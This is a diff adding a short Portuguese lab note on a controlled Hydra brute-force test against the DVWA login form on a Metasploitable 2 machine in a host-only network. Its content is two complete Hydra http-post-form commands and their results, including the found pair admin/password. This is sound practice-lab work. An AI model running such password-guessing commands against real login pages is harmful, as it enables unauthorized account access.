@@ -1,0 +1,13 @@
+Hydra 9.7 — teste controlado do formulário DVWA
+Alvo: 192.168.56.102 (Metasploitable 2 em rede host-only)
+Data/hora informada pelo terminal Kali: 2026-12-04 14:34–14:35
+
+Tentativa inválida para calibrar a condição de falha:
+hydra -l teste -p teste -t 1 -V 192.168.56.102 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:C=/dvwa/login.php:F=Login failed"
+Resultado: 1 tentativa, 0 credenciais válidas encontradas.
+
+Teste das listas pequenas:
+hydra -L usuarios-lab.txt -P senhas-lab.txt -t 1 -f -V 192.168.56.102 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:C=/dvwa/login.php:F=Login failed"
+Resultado reportado pelo Hydra: login admin, senha password; 1 par válido encontrado.
+
+Nota: o par encontrado deve ser confirmado manualmente no DVWA antes de afirmar validação independente. Nenhum cookie de sessão foi incluído nesta evidência.
